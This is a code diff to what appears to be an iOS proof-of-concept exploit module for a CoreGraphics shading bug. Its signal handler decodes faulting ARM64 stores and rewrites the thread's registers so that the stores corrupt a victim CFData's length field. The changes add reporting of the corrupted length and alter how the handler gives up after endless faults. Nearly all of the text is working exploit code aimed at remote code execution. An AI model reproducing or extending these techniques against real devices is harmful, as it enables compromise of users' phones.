@@ -168,6 +168,9 @@ static volatile int       g_faults = 0;
 // and the caller can check CFDataGetLength().
 static volatile int       g_redirects = 0;
 #define RCE_REDIRECT_MAX 4
+// The victim CFData, so the handler can report its length at the moment the
+// redirect budget is spent (the module's own check never runs - see rce_bail).
+static volatile CFDataRef g_rce_cfd = NULL;
 
 // ARM64 STR decoder: immediate (integer 0x39 / SIMD-FP 0x3D / STUR 0x38) and
 // register (SIMD-FP 0x3C, option==3 && S==1 - the iOS 27 form).
@@ -209,7 +212,8 @@ static volatile uintptr_t   g_page = 0;
 #define NPAGES 16
 #define PAGESZ 0x4000ULL
 
-static void force_handler(int sig, siginfo_t *si, void *uc);   // defined below
+static void force_handler(int sig, siginfo_t *si, void *uc);
+static int  sig_of(int s) { return s; }   // defined below
 
 // Bail back to the probe instead of ever handing the signal to the default
 // action.  The old `signal(sig, SIG_DFL); return;` branches were what killed the
@@ -219,15 +223,15 @@ static void force_handler(int sig, siginfo_t *si, void *uc);   // defined below
 static void rce_bail(const char *why) {
     AvePost([NSString stringWithFormat:@"112611 RCE: handler bail - %s", why]);
     g_in_h = 0;
-    if (g_in_probe) siglongjmp(g_jb, 1);
-    // not inside a probe: restore ourselves and let the thread continue
-    struct sigaction sa;
-    memset(&sa, 0, sizeof sa);
-    sa.sa_sigaction = force_handler;
-    sa.sa_flags = SA_SIGINFO;
-    sigemptyset(&sa.sa_mask);
-    sigaction(SIGSEGV, &sa, NULL);
-    sigaction(SIGBUS, &sa, NULL);
+    if (g_in_probe) { siglongjmp(g_jb, 1); return; }
+    // NOT inside a probe: a CoreGraphics worker thread keeps executing the
+    // faulting code on its own.  Re-installing ourselves here turns that into
+    // an endless fault/bail loop (rce7.txt: 627,610 bails, 31 MB of log, and the
+    // module never reaches its verdict).  Hand the signal back to the default
+    // action so the process ends now and the app's own tracer records the
+    // receipt for the next launch to read back.
+    signal(sig_of(SIGSEGV), SIG_DFL);
+    signal(sig_of(SIGBUS), SIG_DFL);
 }
 
 static void force_handler(int sig, siginfo_t *si, void *uc) {
@@ -294,8 +298,13 @@ static void force_handler(int sig, siginfo_t *si, void *uc) {
                           "plausible user address - rejecting the redirect",
                           (unsigned long long)new_base]);
             } else if (++g_redirects > RCE_REDIRECT_MAX) {
+                // The stores have already landed RCE_REDIRECT_MAX times on
+                // g_rce_target.  Report the victim's length HERE, from the
+                // handler: the module's own check never gets to run because the
+                // worker thread keeps faulting after the probe returns.
                 AvePost([NSString stringWithFormat:@"112611 RCE: redirect budget %d reached - "
-                          "falling back to mmap", RCE_REDIRECT_MAX]);
+                          "falling back to mmap; CFDataGetLength(d0)=%ld",
+                          RCE_REDIRECT_MAX, (long)CFDataGetLength(g_rce_cfd)]);
             } else {
             u->uc_mcontext->__ss.__x[rn] = new_base;
             g_rce_redirected = 1;
@@ -516,6 +525,7 @@ NSString *ModShading5RCE(void) {
             g_tid = (volatile pthread_t)pthread_self();
             g_faults = 0;
             g_redirects = 0;
+            g_rce_cfd = d0;
             g_rce_mode = 1;
             g_rce_target = d0_addr + len_offs[li];
             g_rce_redirected = 0; g_sig = 0; g_far = 0; g_pc = 0; g_esr = 0;
